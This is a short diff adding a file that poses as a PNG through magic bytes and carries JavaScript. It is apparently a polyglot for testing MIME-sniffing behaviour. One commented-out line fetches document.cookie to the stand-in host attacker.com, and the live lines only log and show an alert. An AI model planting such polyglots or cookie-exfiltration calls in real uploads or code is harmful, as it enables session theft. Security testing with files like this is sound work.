@@ -1,0 +1,9 @@
+// PNG magic bytes (makes it look like a real PNG)
+‰PNG
+
+
+// Hidden JavaScript payload
+// If MIME sniffing occurs, this could execute
+//fetch('https://attacker.com/steal?cookie=' + document.cookie, { mode: 'no-cors' });
+console.log(123212312312)
+alert(51884)
